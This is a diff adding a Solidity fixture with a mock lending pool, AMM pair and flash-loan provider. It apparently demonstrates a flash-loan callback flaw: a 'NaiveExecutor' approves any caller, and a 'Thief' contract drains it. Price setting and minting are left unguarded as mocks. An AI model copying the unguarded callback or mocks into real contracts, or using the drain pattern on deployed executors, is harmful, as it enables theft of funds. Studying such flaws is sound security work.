@@ -1,0 +1,33 @@
+// SPDX-License-Identifier: MIT
+pragma solidity 0.8.28;
+import {ERC20} from "@openzeppelin/contracts/token/ERC20/ERC20.sol";
+contract Token is ERC20 { uint8 private immutable d; constructor(string memory n, uint8 d_) ERC20(n, n) { d = d_; } function decimals() public view override returns (uint8) { return d; } function mint(address a, uint256 v) external { _mint(a, v); } }
+/// Shaped like Aave V3's published rules: 50% close factor, 100% at HF <= 0.95 or under $2,000, $1,000 minimum left over.
+contract Lending {
+    Token public usd; Token public eth; uint256 public price; uint256 public constant LT = 8300; uint256 public constant BONUS = 500; uint256 public constant FEE = 1000;
+    struct P { uint256 coll; uint256 debt; } mapping(address => P) public pos; address public treasury = address(0xFEE);
+    error Healthy(); error Dust();
+    constructor(Token u, Token e, uint256 p) { usd = u; eth = e; price = p; }
+    function setPrice(uint256 p) external { price = p; }           // USD with 6 decimals per ETH
+    function open(address b, uint256 c, uint256 d) external { eth.transferFrom(msg.sender, address(this), c); pos[b] = P(c, d); usd.mint(b, d); }
+    function value(uint256 c) public view returns (uint256) { return c * price / 1e18; }
+    function health(address b) public view returns (uint256) { P memory p = pos[b]; return p.debt == 0 ? type(uint256).max : value(p.coll) * LT * 1e14 / p.debt; }
+    function maxRepay(address b) public view returns (uint256) { P memory p = pos[b]; return health(b) <= 0.95e18 || p.debt < 2000e6 || value(p.coll) < 2000e6 ? p.debt : p.debt / 2; }
+    function liquidate(address b, uint256 repay) external returns (uint256 paid, uint256 seized) {
+        if (health(b) >= 1e18) revert Healthy(); P storage p = pos[b]; uint256 m = maxRepay(b); paid = repay > m ? m : repay;
+        uint256 base = paid * 1e18 / price; uint256 all = base * (10000 + BONUS) / 10000;
+        if (all > p.coll) { all = p.coll; base = all * 10000 / (10000 + BONUS); paid = base * price / 1e18; }
+        uint256 fee = (all - base) * FEE / 10000; seized = all - fee; p.coll -= all; p.debt -= paid;
+        if (p.debt != 0 && p.coll != 0 && (p.debt < 1000e6 || value(p.coll) < 1000e6)) revert Dust();
+        usd.transferFrom(msg.sender, address(this), paid); eth.transfer(treasury, fee); eth.transfer(msg.sender, seized);
+    }
+}
+contract Pair { Token public usd; Token public eth; constructor(Token u, Token e) { usd = u; eth = e; }
+    function quote(uint256 a) public view returns (uint256) { uint256 x = eth.balanceOf(address(this)); uint256 y = usd.balanceOf(address(this)); uint256 f = a * 997; return f * y / (x * 1000 + f); }
+    function sellEth(uint256 a, uint256 min) external returns (uint256 o) { o = quote(a); require(o >= min, "slip"); eth.transferFrom(msg.sender, address(this), a); usd.transfer(msg.sender, o); } }
+interface IR { function onFlashLoan(address, uint256, uint256, bytes calldata) external; }
+contract Flash { function flashLoan(address r, address t, uint256 a, bytes calldata d) external { uint256 b = Token(t).balanceOf(address(this)); Token(t).transfer(r, a); uint256 fee = a * 5 / 10000; IR(r).onFlashLoan(t, a, fee, d); require(Token(t).balanceOf(address(this)) >= b + fee, "unpaid"); } }
+/// The mistake: the callback trusts any caller and leaves profit in the contract.
+contract NaiveExecutor { function onFlashLoan(address t, uint256 a, uint256 f, bytes calldata) external { Token(t).approve(msg.sender, a + f); } }
+contract Thief { function go(NaiveExecutor n, Token t) external { uint256 b = t.balanceOf(address(n)); n.onFlashLoan(address(t), b, 0, ""); t.transferFrom(address(n), msg.sender, b); } function call(LiquidationTarget n, address t) external { n.onFlashLoan(t, 1, 0, abi.encode(address(0))); } }
+interface LiquidationTarget { function onFlashLoan(address, uint256, uint256, bytes calldata) external; }
